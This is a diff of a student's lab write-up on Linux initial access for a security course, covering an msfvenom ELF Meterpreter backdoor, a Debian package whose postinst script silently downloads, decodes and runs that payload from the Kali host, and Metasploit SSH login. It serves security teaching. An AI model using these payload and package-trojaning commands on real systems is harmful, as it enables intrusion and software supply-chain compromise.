@@ -1,474 +1,384 @@
 # Week 10 - Initial Access on Linux
 
-## Lab Overview
+## Overview
 
-In this lab, I explored three different methods of gaining initial access to a Linux system. These techniques included creating a malicious ELF executable, modifying a Debian package to execute a payload during installation, and using known credentials to establish an SSH session.
+This lab focuses on three Linux initial-access methods: executing an ELF Meterpreter payload, modifying a Debian package's installation script, and logging in through SSH with valid credentials. I also compare Linux Meterpreter enumeration commands with the Windows commands used in earlier labs. All work is limited to my assigned SEC-335 container and Kali VM.
 
-The goal was to understand how attackers can gain an initial foothold on Linux systems and how different methods of payload delivery compare to the Windows techniques covered in previous labs.
+> **Lab status:** In progress. Replace `[RECORD RESULT]` and screenshot placeholders with evidence from the actual lab. Commands marked `<...>` require values from my own environment.
 
 ## Lab Environment
 
-| Component | Description |
-|-----------|-------------|
-| Attacker | Kali Linux |
-| Target | Assigned Linux container |
-| Target OS | Ubuntu Linux |
-| C2 Platform | Metasploit Framework |
-| Network | EasyTier private network |
-| C2 IP | 192.168.77.60 (lab example) |
-| Tools | Metasploit, msfvenom, SSH, dpkg, EasyTier |
+| Component | Configuration |
+| --- | --- |
+| Attacker / C2 | Kali Linux |
+| Linux target | Assigned `ws-XX` container — `[RECORD HOSTNAME]` |
+| Private networking | EasyTier |
+| Example Kali EasyTier IP | `192.168.77.60` — verify before using |
+| Example lab server IP | `192.168.77.50` — verify before using |
+| C2 listening port | `<C2_PORT>` — select an unused port and use it consistently |
+| Tools | OpenSSH, EasyTier, `msfvenom`, Metasploit, Python HTTP server, `dpkg-deb` |
 
 ---
 
-## Task 1 - Setting Up the Lab Environment
+## Phase 1 - Lab Connection and EasyTier
 
-### Step 1: Connecting to the Linux Container
+### 1. Connect to the assigned Linux container
 
-**What I did:**
-
-The first part of the lab involved accessing my assigned Linux container and configuring EasyTier to establish communication between the container, the lab server, and my Kali machine.
-
-I started by installing EasyTier and configuring its systemd service.
+**What I did:** I connected to my assigned container using the lab-provided SSH address, port, and course account. I verified its hostname and current user before changing any settings.
 
 ```bash
-curl -fsSL "https://github.com/EasyTier/EasyTier/blob/main/script/install.sh?raw=true" | sudo bash -s install
+ssh -p <SSH_PORT> <USERNAME>@<LAB_HOST>
+hostname
+id
 ```
 
-After installing EasyTier, I stopped and disabled the existing service configuration.
+**Screenshot 1 — Initial login:** `[INSERT: SSH login showing hostname and id]`
+
+### 2. Install and check EasyTier
+
+**What I did:** I installed EasyTier on the assigned Linux container using the installation command provided in the lab instructions.
 
 ```bash
-sudo systemctl stop easytier@.service
-sudo systemctl disable easytier@.service
+curl -fsSL 'https://github.com/EasyTier/EasyTier/blob/main/script/install.sh?raw=true' | sudo bash -s install
 ```
 
-I then replaced the existing service configuration with the provided lab configuration and reloaded systemd.
+Before changing the service, I checked its installed unit names. This avoids assuming that `easytier@default.service` or `easytier@.service` is the active unit.
 
 ```bash
+systemctl list-unit-files | grep -i easytier
+systemctl list-units --all | grep -i easytier
+```
+
+For an existing `easytier@.service` unit, I can stop or disable the running **instance** shown in the output. The old instructions included `systemctl remove`, but that is not a valid systemctl command. Removing the old unit *file*, if necessary, is a separate filesystem operation and should only be done after verifying its path.
+
+**What I did next:** I downloaded the service file assigned to me in the course instructions, verified its local filename, and installed it as `easytier.service`.
+
+```bash
+ls -l *easytier*.service
+sudo cp <DOWNLOADED_SERVICE_FILE>.service /etc/systemd/system/easytier.service
 sudo systemctl daemon-reload
 sudo systemctl enable easytier.service
 sudo systemctl start easytier.service
+sudo systemctl status easytier.service --no-pager
 ```
 
-To verify that EasyTier was running, I used:
+If `enable` or `start` fails, I will check the exact error rather than repeating the command:
 
 ```bash
-sudo systemctl status easytier.service
+sudo journalctl -u easytier.service -n 50 --no-pager
+```
+
+**What this shows:** EasyTier places my container and Kali machine on the same private lab network. I verified the peer list and connected IP addresses rather than assuming the example addresses are my own.
+
+```bash
 sudo easytier-cli peer
+ip -br addr
 ```
 
-**What this accomplishes:**
+**Screenshot 2 — EasyTier peers:** `[INSERT: systemctl status and peer table showing the expected lab devices]`
 
-EasyTier creates a private network that allows the Kali machine and Linux container to communicate. This connection is necessary for transferring files and receiving connections during the later exercises.
+### 3. Check SSH on Kali
 
-**Screenshot 1 - EasyTier Configuration**
-
-[INSERT SCREENSHOT 1 HERE - Show the EasyTier service running and the peer list displaying the connected lab machines.]
-
-### Step 2: Verifying SSH on Kali
-
-**What I did:**
-
-I checked whether the SSH service was running on my Kali machine.
+**What I did:** I checked whether an SSH server was available on Kali.
 
 ```bash
-ps -ef | grep sshd
+ps -ef | grep '[s]shd'
 ```
 
-If SSH was not available, the lab instructions provided the following commands to install and enable it:
+If missing, the course instructions provide:
 
 ```bash
 sudo apt update
 sudo apt install openssh-server
 sudo systemctl enable ssh
 sudo systemctl start ssh
+sudo systemctl status ssh --no-pager
 ```
 
-**What this accomplishes:**
+Finally, I checked connectivity to the assigned container over EasyTier:
 
-SSH allows remote terminal access between Linux systems and provides a way to manage machines over the network.
+```bash
+ping -c 3 <TARGET_EASYTIER_IP>
+nc -vz <TARGET_EASYTIER_IP> <SSH_PORT>
+```
 
-**Screenshot 2 - SSH Verification**
-
-[INSERT SCREENSHOT 2 HERE - Show the SSH service running on Kali.]
+**Screenshot 3 — Network verification:** `[INSERT: Kali and target connectivity, or SSH service status]`
 
 ---
 
-## Task 2 - Creating a Linux ELF Backdoor
+## Phase 2 - Linux ELF Backdoor and Meterpreter Enumeration
 
-### Step 1: Generating the Payload
+### 1. Generate the ELF file
 
-**What I did:**
+**What I did:** I used `msfvenom` on Kali to generate a Linux x64 Meterpreter reverse TCP executable. The format is `elf` rather than the `exe` format used in earlier Windows exercises.
 
-I used `msfvenom` to create a Linux-compatible Meterpreter payload.
+```bash
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<KALI_EASYTIER_IP> LPORT=<C2_PORT> -f elf -o backdoor
+file backdoor
+ls -lh backdoor
+```
 
-In previous Windows labs, executable payloads were generated using the PE executable format. Linux uses ELF (Executable and Linkable Format), so the output format needed to be changed.
+| Argument | Meaning |
+| --- | --- |
+| `linux/x64/meterpreter/reverse_tcp` | Linux Meterpreter reverse TCP payload |
+| `LHOST` | Kali's IP reachable from the target (not necessarily its other interface IP) |
+| `LPORT` | Selected listening port; must match the handler |
+| `-f elf` | Linux executable output format |
+| `-o backdoor` | Output file |
 
-The payload selected for this lab was:
+**Screenshot 4 — Payload creation:** `[INSERT: msfvenom output and file identification]`
+
+### 2. Configure the listener and serve the file
+
+**What I did:** I started a Metasploit handler on Kali using the same payload, IP, and port selected when generating the ELF file. The following commands are run at the `msf6 >` prompt, **not** in the Linux shell.
 
 ```text
-linux/x64/meterpreter/reverse_tcp
+msfconsole
+use exploit/multi/handler
+set PAYLOAD linux/x64/meterpreter/reverse_tcp
+set LHOST <KALI_EASYTIER_IP>
+set LPORT <C2_PORT>
+show options
+run
 ```
 
-The lab's example command was:
+In another Kali terminal, I served the directory containing the generated ELF file:
 
 ```bash
-msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=C2_PORT -f elf -o backdoor
+cd <DIRECTORY_CONTAINING_BACKDOOR>
+python3 -m http.server 8000 --bind 0.0.0.0
 ```
 
-The important options were:
-
-| Option | Purpose |
-|--------|---------|
-| `-p` | Selects the payload |
-| `LHOST` | Specifies the callback IP address |
-| `LPORT` | Specifies the callback port |
-| `-f elf` | Generates a Linux executable |
-| `-o backdoor` | Names the output file |
-
-**What this accomplishes:**
-
-The generated executable is designed to establish a reverse Meterpreter connection to the attacker-controlled listener when executed on the Linux target.
-
-**Screenshot 3 - ELF Payload Generation**
-
-[INSERT SCREENSHOT 3 HERE - Show msfvenom generating the ELF executable.]
-
-### Step 2: Transferring and Executing the Payload
-
-**What I did:**
-
-The next step was to stage the generated executable on Kali and transfer it to the assigned Linux container.
-
-I used the same general file-transfer approach from earlier Windows labs, with Python's HTTP server serving files over the network.
+On **my assigned container only**, I downloaded and executed the test file:
 
 ```bash
-python3 -m http.server 8000
+curl -f http://<KALI_EASYTIER_IP>:8000/backdoor -o /tmp/backdoor
+chmod +x /tmp/backdoor
+/tmp/backdoor
 ```
 
-After transferring the ELF executable to the Linux container, the lab called for executing it and receiving the connection through a Metasploit handler.
+`8000` is the **download server port**, while `<C2_PORT>` is the **reverse connection port**. They serve different purposes and do not need to be the same.
 
-**What this accomplishes:**
+If the callback does not arrive, I will first confirm connectivity and that the payload and handler use the same IP, port, and payload type. A successful download alone does not confirm a Meterpreter session.
 
-This demonstrates how a malicious Linux executable can be delivered to a system and used to establish an interactive session with a remote C2 platform.
+### 3. Verify Meterpreter access
 
-### Step 3: Verifying the Meterpreter Session
-
-**What I did:**
-
-Once the payload was executed, the objective was to confirm that Meterpreter had established a connection to the Linux target.
-
-The assignment specifically required running the `hostname` command through the Metasploit session.
-
-**Screenshot 4 - Successful Meterpreter Connection**
-
-[INSERT SCREENSHOT 4 HERE - REQUIRED: Show the Metasploit session and the hostname command being executed against the Linux target.]
-
-**What this demonstrates:**
-
-A successful connection establishes an initial foothold on the Linux system. From this session, additional information about the target can be collected.
-
----
-
-## Task 3 - Linux Meterpreter Enumeration
-
-### Step 1: Comparing Windows and Linux Commands
-
-**What I did:**
-
-After establishing a Meterpreter session, the next objective was to compare Linux enumeration capabilities with the commands used during the previous Windows exercises.
-
-The assignment required testing six Meterpreter enumeration commands and recording whether they worked on Linux.
-
-### Enumeration Results
-
-| Command | Worked on Linux? | Notes |
-|---------|------------------|-------|
-| `sysinfo` | [Y/N] | [Record output] |
-| `getuid` | [Y/N] | [Record output] |
-| `getpid` | [Y/N] | [Record output] |
-| `ps` | [Y/N] | [Record output] |
-| `ipconfig` | [Y/N] | [Record output] |
-| `shell` | [Y/N] | [Record output] |
-
-*These are suggested commands for the comparison. Replace them with the six commands actually tested and record their real results.*
-
-**What this demonstrates:**
-
-Although Meterpreter is available for both Windows and Linux, its capabilities can vary depending on the operating system and payload type.
-
-Testing each command helps identify which enumeration techniques are transferable between platforms and which require different tools.
-
-**Screenshot 5 - Linux Meterpreter Enumeration**
-
-[INSERT SCREENSHOT 5 HERE - Show enumeration commands being executed and their output in the Meterpreter session.]
-
----
-
-## Task 4 - Modifying a Debian Package
-
-### Step 1: Obtaining a Legitimate Package
-
-**What I did:**
-
-The next exercise involved modifying a legitimate Debian installation package to demonstrate how software installation can become an initial-access method.
-
-The assignment used Wave Terminal as its example application.
+**What I did:** The assignment requires showing `hostname` running through the Metasploit session. After connecting, I can open a system shell from Meterpreter, run `hostname`, and return to Meterpreter.
 
 ```text
-waveterm-linux-amd64-0.14.5.deb
+meterpreter > shell
+$ hostname
+$ exit
 ```
 
-Debian packages contain application files, metadata, and optional installation scripts.
+**Result:** `[RECORD THE ACTUAL HOSTNAME AND SESSION STATUS]`
 
-These scripts can execute automatically during installation.
+**Screenshot 5 — REQUIRED, hostname:** `[INSERT: open Metasploit session and hostname output from target]`
 
-### Step 2: Extracting the Package
+### 4. Test six enumeration commands
 
-**What I did:**
+**What I did:** I tested six Meterpreter commands to see which Windows commands also work in my Linux session. The table below lists proposed commands; I will only mark results after testing them.
 
-I used `dpkg-deb` to extract the package contents into a directory that could be inspected and modified.
+| Meterpreter command | Worked on Linux? | What happened |
+| --- | --- | --- |
+| `sysinfo` | `[Y/N]` | `[RECORD RESULT]` |
+| `getuid` | `[Y/N]` | `[RECORD RESULT]` |
+| `getpid` | `[Y/N]` | `[RECORD RESULT]` |
+| `ps` | `[Y/N]` | `[RECORD RESULT]` |
+| `ipconfig` | `[Y/N]` | `[RECORD RESULT]` |
+| `shell` | `[Y/N]` | `[RECORD RESULT]` |
+
+**What this demonstrates:** Meterpreter features differ by payload and operating system. I will record actual errors or limitations rather than assuming Linux supports every Windows command.
+
+**Screenshot 6 — Enumeration:** `[INSERT: tested Meterpreter commands and their output]`
+
+---
+
+## Phase 3 - Modify a Debian Package
+
+### 1. Obtain and extract a legitimate package
+
+**What I did:** I obtained a legitimate `.deb` package from its project's download source. The instructor uses `waveterm-linux-amd64-0.14.5.deb` as an example; the filename below must match the file I actually downloaded.
 
 ```bash
+ls -lh *.deb
+dpkg-deb --info waveterm-linux-amd64-0.14.5.deb
 dpkg-deb -R waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5
-cd waveterm-linux-amd64-0.14.5/
-cd DEBIAN/
-ls
+cd waveterm-linux-amd64-0.14.5/DEBIAN
+ls -la
 ```
 
-**What this accomplishes:**
+**What this shows:** `dpkg-deb -R` extracts package content and control files. The `DEBIAN` directory may contain maintainer scripts such as `postinst`, which can run during installation. `postinst` is not guaranteed to be present in every package.
 
-The `-R` option extracts both the application files and the Debian package control files.
+**Screenshot 7 — Extraction:** `[INSERT: package metadata and DEBIAN directory contents]`
 
-The `DEBIAN` directory contains package metadata and maintainer scripts that can execute during installation.
+### 2. Inspect the `postinst` script
 
-**Screenshot 6 - Extracted Debian Package**
-
-[INSERT SCREENSHOT 6 HERE - Show the extracted package directory and the contents of the DEBIAN folder.]
-
-### Step 3: Examining the Post-Installation Script
-
-**What I did:**
-
-I examined the package's `postinst` script using a text editor.
+**What I did:** I checked whether the package already had a post-installation script and opened it for examination.
 
 ```bash
+ls -l postinst
 nano postinst
 ```
 
-The `postinst` file is a maintainer script that Debian's package manager executes after unpacking the application's files.
+**What this demonstrates:** Debian packages can run installation-time scripts, often with administrative privileges when installed with `sudo dpkg -i`. The course exercise modifies this step so a laboratory callback runs during installation. The actual added line and the results must be documented after testing; an empty or missing `postinst` requires creating a correctly formatted, executable shell script rather than assuming a script exists.
 
-During this exercise, the installation script was modified to include a callback payload that would run when the package was installed.
+**Screenshot 8 — Installation script:** `[INSERT: DEBIAN/postinst showing the actual changes made in the lab]`
 
-The lab also examined output redirection and background execution so the added process would not interrupt package installation.
+### 3. Stage the lab file and prepare the package
 
-**What this demonstrates:**
-
-Debian installation scripts can execute with elevated privileges during software installation.
-
-If an attacker modifies a trusted package before it reaches the user, the installation process may also execute unauthorized commands.
-
-**Screenshot 7 - Modified Post-Installation Script**
-
-[INSERT SCREENSHOT 7 HERE - Show the edited DEBIAN/postinst file with the added lab payload.]
-
-### Step 4: Backing Up and Rebuilding the Package
-
-**What I did:**
-
-Before rebuilding the modified package, I preserved a copy of the original installation file.
+**What I did:** The instructor's example stages an encoded version of the Linux ELF file from Kali. Encoding changes how it is transferred, not what the executable does. The command below is run on Kali from the directory containing the previously generated `backdoor` file.
 
 ```bash
-cd ../../
+base64 backdoor > y.b
+python3 -m http.server 4000 --bind 0.0.0.0
+```
+
+The original lab instructions use a command in `postinst` that retrieves and decodes `y.b` into `/dev/shm/runrun` and runs it. For the course-controlled test, the command is:
+
+```bash
+curl -fsS http://<KALI_EASYTIER_IP>:4000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &
+```
+
+I must replace `<KALI_EASYTIER_IP>` before inserting it. I will place the command **before any final `exit 0`** in the existing `postinst` script so it is not skipped. If the package has no `postinst`, I must create a valid shell script beginning with `#!/bin/sh`, then make it executable:
+
+```bash
+chmod 755 postinst
+head -n 2 postinst
+```
+
+I will confirm that my target can reach the HTTP server and inspect the actual file contents before testing. Because the command backgrounds the program and silences its output, a failed download may not generate an obvious installation error. The downloaded file and handler must match the ELF payload created earlier.
+
+**Important correction:** `/dev/shm` is memory-backed storage, but files placed there are still visible to filesystem searches while they exist. This is **not** equivalent to a truly fileless payload.
+
+### 4. Back up and rebuild the package
+
+**What I did:** After saving my modified installation script, I returned to the parent directory, preserved the original package, rebuilt the modified version, and checked its metadata.
+
+```bash
+cd ../..
 mv waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5.deb.bk
-```
-
-I then used `dpkg-deb` to rebuild the modified directory into a Debian installation package.
-
-```bash
 dpkg-deb -b waveterm-linux-amd64-0.14.5
+dpkg-deb --info waveterm-linux-amd64-0.14.5.deb
+dpkg-deb --ctrl-tarfile waveterm-linux-amd64-0.14.5.deb | tar -tvf -
 ```
 
-**What this accomplishes:**
+If the rebuilt package is named differently, I will use the actual generated filename for the install command.
 
-The command packages the extracted directory into a new `.deb` file while retaining the modifications made to its installation scripts.
+**Screenshot 9 — Rebuild:** `[INSERT: rebuilt package and metadata check]`
 
-Keeping the original package provides a clean version for comparison and restoration after testing.
+### 5. Install and verify
 
-**Screenshot 8 - Rebuilt Debian Package**
-
-[INSERT SCREENSHOT 8 HERE - Show the dpkg-deb rebuild process and the resulting package file.]
-
-### Step 5: Testing the Modified Package
-
-**What I did:**
-
-The final part of this exercise involved testing the modified package on the assigned Linux container.
-
-The package was installed using Debian's package manager while a Metasploit listener was configured to receive the expected callback.
-
-The installation command was:
+**What I did:** I tested the modified package on my assigned container while monitoring the C2 handler configured for the ELF payload. I used the actual rebuilt package filename:
 
 ```bash
 sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
 ```
 
-The objective was to verify that the installation completed and the additional payload initiated a connection back to the C2 system.
+**Result:** `[RECORD WHETHER INSTALLATION COMPLETED, WHETHER A CALLBACK ARRIVED, AND ANY ERROR OUTPUT]`
 
-**What this demonstrates:**
+**Screenshot 10 — Package installation:** `[INSERT: dpkg installation output]`
 
-Software packages can become a delivery mechanism for malicious code when an attacker can modify their contents.
+**Screenshot 11 — C2 result:** `[INSERT: actual callback/session result]`
 
-This technique is particularly dangerous because package installation may execute maintainer scripts with root privileges.
+**Required video evidence:** `[INSERT LINK TO VIDEO SHOWING THE .deb INSTALLATION AND C2 CALLBACK]`
 
-**Screenshot 9 - Debian Package Installation**
+### 6. Clean up the test file
 
-[INSERT SCREENSHOT 9 HERE - Show installation of the modified Debian package.]
-
-**Screenshot 10 - Metasploit Callback**
-
-[INSERT SCREENSHOT 10 HERE - Show the resulting connection on the C2 system, if successful.]
-
-**Required Video Evidence:**
-
-[INSERT VIDEO LINK HERE - The assignment requires a recording showing the .deb package being installed and the RAT connecting to the C2.]
-
-### Step 6: Removing the Test Payload
-
-**What I did:**
-
-After testing, the assignment required deleting the temporary executable stored in the memory-backed `/dev/shm` directory.
+**What I did:** I removed the temporary test executable from the memory-backed filesystem after testing.
 
 ```bash
-sudo rm /dev/shm/runrun
+sudo rm -f /dev/shm/runrun
 ```
-
-This cleanup step removes the temporary test file from the target system.
 
 ---
 
-## Task 5 - Initial Access Through SSH Credentials
+## Phase 4 - SSH Access with Known Credentials
 
-### Step 1: Understanding Credential Reuse
+### 1. Identify the assigned SSH service
 
-**What I did:**
-
-The final initial-access technique involved using valid SSH credentials to establish a remote session.
-
-Unlike the previous methods, this exercise did not require executing a malicious application or modifying an installation package.
-
-Instead, it demonstrated how access can be obtained when valid credentials are already known.
-
-### Step 2: Configuring Metasploit SSH Login
-
-**What I did:**
-
-I used the Metasploit Framework's SSH login scanner to test authentication against my assigned Linux container.
-
-The module used for the exercise was:
-
-```text
-auxiliary/scanner/ssh/ssh_login
-```
-
-I loaded the module and checked its available settings.
+**What I did:** I verified that the SSH port of my assigned container was reachable from Kali before testing the course-authorized credentials.
 
 ```bash
+nc -vz <TARGET_EASYTIER_IP> <TARGET_SSH_PORT>
+```
+
+**What this shows:** A successful TCP connection means the SSH port is reachable; it does not prove that a username and password are valid.
+
+### 2. Configure Metasploit's SSH login module
+
+**What I did:** I loaded the module and checked its options. All `use`, `set`, `show options`, and `run` lines below are entered **inside Metasploit**.
+
+```text
 msfconsole
 use auxiliary/scanner/ssh/ssh_login
 show options
+set RHOSTS <TARGET_EASYTIER_IP>
+set RPORT <TARGET_SSH_PORT>
+set USERNAME <ASSIGNED_COURSE_USERNAME>
+set PASSWORD <COURSE_PASSWORD>
+show options
+run
 ```
 
-The important settings were:
+I used only my assigned container and credentials provided for the course. I have not published the shared course password in this public wiki.
 
-| Setting | Purpose |
-|---------|---------|
-| `RHOSTS` | Address of the target Linux container |
-| `RPORT` | SSH service port |
-| `USERNAME` | Account used for authentication |
-| `PASSWORD` | Known lab account password |
+**Screenshot 12 — SSH module:** `[INSERT: Metasploit module options; redact password if visible]`
 
-I configured the module with the assigned container information and ran the authentication test.
+### 3. Check the session
 
-**What this accomplishes:**
+**What I did:** I checked whether Metasploit opened a session using the supplied SSH credentials.
 
-The SSH login module automates the process of attempting authentication against an SSH service.
-
-In this lab, it was used with authorized course credentials rather than passwords obtained through an actual attack.
-
-**Screenshot 11 - SSH Login Module Configuration**
-
-[INSERT SCREENSHOT 11 HERE - Show the Metasploit ssh_login module and configured options. Hide any displayed password.]
-
-### Step 3: Verifying the SSH Session
-
-**What I did:**
-
-After running the SSH login module, the objective was to confirm that a session had been established.
-
-I used the following Metasploit command to display available sessions.
-
-```bash
+```text
 sessions
 ```
 
-**What this demonstrates:**
+**Result:** `[RECORD SESSION ID, TARGET, AND WHETHER AUTHENTICATION SUCCEEDED]`
 
-Valid credentials can provide an attacker with initial access without requiring exploitation of a software vulnerability.
+**Screenshot 13 — REQUIRED, sessions:** `[INSERT: Metasploit sessions output]`
 
-This exercise highlights how credential compromise and password reuse can become significant security risks.
-
-**Screenshot 12 - Successful SSH Session**
-
-[INSERT SCREENSHOT 12 HERE - REQUIRED: Show the output of the sessions command in Metasploit.]
+**What this demonstrates:** Initial access can result from valid credentials, even without exploiting a software vulnerability. This lab simulates that situation with an authorized account.
 
 ---
 
-## Task 6 - Verification and Cleanup
+## Phase 5 - Verification and Cleanup
 
-### Step 1: Verifying Initial Access
+### Evidence checklist
 
-The lab covered three methods of gaining access to a Linux system.
+| Requirement | Evidence | Result |
+| --- | --- | --- |
+| EasyTier peer connectivity | Screenshot 2 | `[PASS / NOT YET]` |
+| ELF Meterpreter session and `hostname` | Screenshot 5 | `[PASS / NOT YET]` |
+| Six Linux Meterpreter commands | Table and Screenshot 6 | `[PASS / NOT YET]` |
+| Debian package extract and rebuild | Screenshots 7–9 | `[PASS / NOT YET]` |
+| Debian package installation and callback | Screenshots 10–11 and video | `[PASS / NOT YET]` |
+| SSH login module and session | Screenshots 12–13 | `[PASS / NOT YET]` |
 
-| Technique | Objective | Verification |
-|-----------|-----------|--------------|
-| ELF Backdoor | Establish a reverse Meterpreter connection | Run `hostname` through the session |
-| Modified Debian Package | Execute a payload during package installation | Confirm callback to Metasploit |
-| SSH Credentials | Authenticate remotely with valid credentials | Display the active session using `sessions` |
+### Cleanup
 
-Each method demonstrates a different initial-access opportunity.
+**What I did:** After testing, I removed temporary files, ended lab sessions, and restored the clean package where applicable. I checked running processes to confirm no unnecessary lab executables remained.
 
-### Step 2: Cleaning Up the Lab
+```bash
+rm -f /tmp/backdoor
+sudo rm -f /dev/shm/runrun
+ps -ef | grep -E '[b]ackdoor|[r]unrun'
+```
 
-**What I did:**
+If restoring the original `.deb`, I copied the backed-up file to a name ending in `.deb` before reinstalling it:
 
-The final portion of the assignment focused on removing temporary files and terminating any sessions created during testing.
+```bash
+cp waveterm-linux-amd64-0.14.5.deb.bk waveterm-clean.deb
+sudo dpkg -i waveterm-clean.deb
+```
 
-The cleanup process included:
+In Metasploit, I will stop only the listeners and sessions I created for this exercise rather than indiscriminately terminating unrelated sessions.
 
-- Removing temporary payload files.
-- Closing active Meterpreter and SSH sessions.
-- Stopping Metasploit listeners.
-- Removing the modified package or restoring the original package.
-- Checking for remaining test processes.
-
-The purpose of cleanup was to return the assigned Linux environment to its original state and avoid leaving behind unnecessary processes or files.
-
-**Screenshot 13 - Final Verification and Cleanup**
-
-[INSERT SCREENSHOT 13 HERE - Show cleanup commands and verification that the temporary files or processes have been removed.]
+**Screenshot 14 — Cleanup:** `[INSERT: cleanup and final verification, if required]`
 
 ---
 
 ## Conclusion
 
-This lab demonstrated three different methods of obtaining initial access to a Linux system.
+This lab explores three different routes to initial access on Linux. Generating an ELF payload highlights the difference between Linux and Windows executable formats and shows how a Meterpreter connection depends on correct network and handler settings. Examining and rebuilding a Debian package demonstrates why installation scripts must be treated as privileged code and why software distribution integrity matters. Finally, testing SSH credentials shows that a valid account can provide access without a software vulnerability.
 
-The first method involved creating an ELF executable with msfvenom and using Meterpreter to establish a remote connection. This showed how techniques previously used against Windows systems can be adapted to Linux.
-
-The second method focused on modifying a Debian package. By examining the `postinst` script, I learned how software installation can execute additional commands with elevated privileges and how package tampering creates a security risk.
-
-The third method involved authenticating to SSH using known credentials through Metasploit. This demonstrated that initial access does not always require a software exploit, since valid credentials can provide a direct path into a system.
-
-Overall, this lab helped me better understand how initial access works on Linux, how different delivery methods can be used, and how Meterpreter and Metasploit can interact with a compromised system.
-
-It also reinforced the importance of understanding software installation behavior, credential security, and the differences between Windows and Linux post-exploitation tools.
+The main takeaway is that successful initial access depends on more than running a command: the target address, listening ports, operating-system format, file permissions, package behavior, and authentication settings all need to match the environment. I will finish this section with the real output and screenshots from my assigned container rather than reporting unverified results.
